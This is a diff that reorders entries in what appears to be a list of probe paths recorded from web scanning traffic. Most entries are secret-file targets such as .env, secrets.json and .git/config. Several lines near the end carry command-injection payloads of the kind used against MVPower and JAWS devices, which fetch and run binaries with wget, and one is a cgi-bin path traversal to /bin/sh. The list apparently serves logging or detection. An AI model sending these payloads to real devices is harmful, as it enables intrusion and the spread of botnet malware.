@@ -39,8 +39,8 @@ frontend/.env
 server/.env
 mcp
 admin/.env
-config.js
 .well-known/security.txt
+config.js
 security.txt
 docker-compose.yaml
 secrets.json
@@ -97,13 +97,13 @@ backup/.env
 secrets.yml
 sendgrid.env
 staging/.env
+aaa9
 config.env
 debug.log
 web.config
 application.properties
 shop/.env
 .env.local.php
-aaa9
 error.log
 settings.json
 info
@@ -214,6 +214,7 @@ wp-config.php.backup
 .claude/.env
 .env/.env
 Application/.env
+aab8
 api/test
 beta/
 claude.env
@@ -243,7 +244,6 @@ test/phpinfo/
 tests/
 tmp/
 twilio.env
-aab8
 admin/config.php
 .aws/config
 favicon.ico/
@@ -286,6 +286,7 @@ build/.env
 login.jsp
 .docker/config.json
 .env.preprod
+Bin/ScreenConnect.ClientSetup.msi_e=Access_y=Guest
 HNAP1
 app/.git/config
 config/secrets.yml
@@ -301,7 +302,6 @@ icanhazip.com:443
 www/.git/config
 .env.ci
 .env.sample
-Bin/ScreenConnect.ClientSetup.msi_e=Access_y=Guest
 actuator/env
 cgi-bin/.%2e/.%2e/.%2e/.%2e/.%2e/.%2e/.%2e/.%2e/.%2e/.%2e/bin/sh
 files/
@@ -2105,6 +2105,7 @@ shared/.env.staging
 shared/.env.swp
 shared/.env.test
 shared/.env.uat
+shell_cd+/tmp_rm_DEFANGED+__wget+127.0.0.1/jaws_sh+/tmp/jaws
 shopdb/index.php_lang=en
 signin
 site/.git/config
@@ -4954,7 +4955,6 @@ sftp.ini
 shared/.env.jpg
 shared/sendgrid.env
 shell__cd__IFS_/tmp_rm__IFS_-rf__IFS_wget.sh_wget__IFS_http://127.0.0.1/wget.sh_busybox__IFS_wget__IFS_http://127.0.0.1/wget.sh_sh__IFS_wget.sh__IFS_mvpower__
-shell_cd+/tmp_rm_DEFANGED+__wget+127.0.0.1/jaws_sh+/tmp/jaws
 shell_cmd=cd+/tmp%3Bwget+-q+http://127.0.0.1/a3f8d2/kaizen.mips+-O+.k%3Bchmod+777+.k%3B./.k+selfrep.mvp%3Bwget+-q+http://127.0.0.1/a3f8d2/kaizen.mpsl+-O+.k%3Bchmod+777+.k%3B./.k+selfrep.mvp%3Bwget+-q+http://127.0.0.1/a3f8d2/kaizen.arm7+-O+.k%3Bchmod+777+.k%3B./.k+selfrep.mvp
 shibboleth/.env
 ship/.env
